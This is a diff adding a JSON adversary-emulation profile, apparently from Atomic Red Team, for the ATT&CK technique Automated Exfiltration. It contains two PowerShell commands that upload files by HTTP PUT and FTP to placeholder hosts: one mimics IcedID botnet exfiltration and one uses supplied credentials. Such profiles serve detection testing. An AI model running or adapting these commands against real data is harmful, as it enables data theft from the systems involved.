@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1020",
+  "name": "T1020: Automated Exfiltration",
+  "tactical_phase": "Exfiltration",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1020.",
+  "technique_ids": [
+    "T1020"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1020",
+      "technique_name": "Automated Exfiltration",
+      "name": "IcedID Botnet HTTP PUT",
+      "auto_generated_guid": "9c780d3d-3a14-4278-8ee5-faaeb2ccfbe0",
+      "executor": "powershell",
+      "command": "$fileName = \"#{file}\"\n$url = \"#{domain}\"\n$file = New-Item -Force $fileName -Value \"This is ART IcedID Botnet Exfil Test\"\n$contentType = \"application/octet-stream\"\ntry {Invoke-WebRequest -Uri $url -Method Put -ContentType $contentType -InFile $fileName} catch{}"
+    },
+    {
+      "technique_id": "T1020",
+      "technique_name": "Automated Exfiltration",
+      "name": "Exfiltration via Encrypted FTP",
+      "auto_generated_guid": "5b380e96-b0ef-4072-8a8e-f194cb9eb9ac",
+      "executor": "powershell",
+      "command": "$sampleData = \"Sample data for exfiltration test\"\nSet-Content -Path \"#{sampleFile}\" -Value $sampleData\n$ftpUrl = \"#{ftpServer}\"\n$creds = Get-Credential -Credential \"#{credentials}\"\nInvoke-WebRequest -Uri $ftpUrl -Method Put -InFile \"#{sampleFile}\" -Credential $creds\n"
+    }
+  ]
+}
